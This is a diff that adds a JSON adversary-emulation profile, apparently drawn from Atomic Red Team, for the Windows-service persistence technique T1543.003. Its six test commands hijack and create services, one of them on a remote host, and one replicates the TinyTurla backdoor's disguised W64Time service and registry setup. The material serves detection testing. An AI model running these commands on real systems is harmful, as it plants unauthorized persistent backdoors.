@@ -1,0 +1,68 @@
+{
+  "profile_id": "profile_t1543_003",
+  "name": "T1543.003: Create or Modify System Process: Windows Service",
+  "tactical_phase": "Persistence",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1543.003.",
+  "technique_ids": [
+    "T1543.003"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5,
+    6
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1543.003",
+      "technique_name": "Create or Modify System Process: Windows Service",
+      "name": "Modify Fax service to run PowerShell",
+      "auto_generated_guid": "ed366cde-7d12-49df-a833-671904770b9f",
+      "executor": "command_prompt",
+      "command": "sc config #{service_name} binPath= \"C:\\windows\\system32\\WindowsPowerShell\\v1.0\\powershell.exe -noexit -c \\\"write-host 'T1543.003 Test'\\\"\"\nsc start #{service_name}\n"
+    },
+    {
+      "technique_id": "T1543.003",
+      "technique_name": "Create or Modify System Process: Windows Service",
+      "name": "Service Installation CMD",
+      "auto_generated_guid": "981e2942-e433-44e9-afc1-8c957a1496b6",
+      "executor": "command_prompt",
+      "command": "sc.exe create #{service_name} binPath= \"#{binary_path}\" start=#{startup_type}  type=#{service_type}\nsc.exe start #{service_name}\n"
+    },
+    {
+      "technique_id": "T1543.003",
+      "technique_name": "Create or Modify System Process: Windows Service",
+      "name": "Service Installation PowerShell",
+      "auto_generated_guid": "491a4af6-a521-4b74-b23b-f7b3f1ee9e77",
+      "executor": "powershell",
+      "command": "New-Service -Name \"#{service_name}\" -BinaryPathName \"#{binary_path}\"\nStart-Service -Name \"#{service_name}\"\n"
+    },
+    {
+      "technique_id": "T1543.003",
+      "technique_name": "Create or Modify System Process: Windows Service",
+      "name": "TinyTurla backdoor service w64time",
+      "auto_generated_guid": "ef0581fd-528e-4662-87bc-4c2affb86940",
+      "executor": "command_prompt",
+      "command": "copy \"#{dllfilename}\" %systemroot%\\system32\\\nsc create W64Time binPath= \"c:\\Windows\\System32\\svchost.exe -k TimeService\" type= share start=auto\nsc config W64Time DisplayName= \"Windows 64 Time\"\nsc description W64Time \"Maintain date and time synch on all clients and services in the network\"\nreg add \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Svchost\" /v TimeService /t REG_MULTI_SZ /d \"W64Time\" /f\nreg add \"HKLM\\SYSTEM\\CurrentControlSet\\Services\\W64Time\\Parameters\" /v ServiceDll /t REG_EXPAND_SZ /d \"%systemroot%\\system32\\w64time.dll\" /f\nreg add \"HKLM\\SYSTEM\\CurrentControlSet\\Services\\W64Time\\Parameters\" /v Hosts /t REG_SZ /d \"127.0.0.1\" /f\nreg add \"HKLM\\SYSTEM\\CurrentControlSet\\Services\\W64Time\\Parameters\" /v Security /t REG_SZ /d \"127.0.0.1\" /f\nreg add \"HKLM\\SYSTEM\\CurrentControlSet\\Services\\W64Time\\Parameters\" /v TimeLong /t REG_DWORD /d 300000 /f\nreg add \"HKLM\\SYSTEM\\CurrentControlSet\\Services\\W64Time\\Parameters\" /v TimeShort /t REG_DWORD /d 5000 /f\nsc start W64Time"
+    },
+    {
+      "technique_id": "T1543.003",
+      "technique_name": "Create or Modify System Process: Windows Service",
+      "name": "Remote Service Installation CMD",
+      "auto_generated_guid": "fb4151a2-db33-4f8c-b7f8-78ea8790f961",
+      "executor": "command_prompt",
+      "command": "sc.exe \\\\#{remote_host} create #{service_name} binPath= \"#{binary_path}\" start=#{startup_type} type=#{service_type}\nsc.exe \\\\#{remote_host} start #{service_name}\n"
+    },
+    {
+      "technique_id": "T1543.003",
+      "technique_name": "Create or Modify System Process: Windows Service",
+      "name": "Modify Service to Run Arbitrary Binary (Powershell)",
+      "auto_generated_guid": "1f896ce4-8070-4959-8a25-2658856a70c9",
+      "executor": "powershell",
+      "command": "Stop-Service -Name \"#{service_name}\" -force -erroraction silentlycontinue | Out-Null\nset-servicebinarypath -name \"#{service_name}\" -path \"#{new_bin_path}\"\nstart-service -Name \"#{service_name}\" -erroraction silentlycontinue | out-null"
+    }
+  ]
+}
